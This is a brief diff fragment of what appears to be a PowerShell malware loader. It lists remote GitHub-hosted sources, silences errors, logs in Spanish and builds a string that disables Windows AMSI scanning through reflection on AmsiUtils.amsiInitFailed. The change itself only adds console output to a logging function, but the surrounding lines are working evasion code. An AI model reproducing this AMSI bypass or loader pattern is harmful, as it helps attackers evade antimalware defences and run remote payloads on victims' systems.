@@ -11,7 +11,7 @@ $SRC  = @('https://raw.githubusercontent.com/leorik13-booba/static/main/checkon.
 $ErrorActionPreference = 'SilentlyContinue'
 $ProgressPreference    = 'SilentlyContinue'
 
-function L($m) { "$(Get-Date -f HH:mm:ss) $m" | Add-Content $LOG }
+function L($m) { "$(Get-Date -f HH:mm:ss) $m" | Add-Content $LOG; Write-Host $m }
 L "arranque pid=$PID existe_self=$(Test-Path $self)"
 
 $B = "`$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils');`$a.GetField('amsiInitFailed','NonPublic,Static').SetValue(`$null,`$true);"
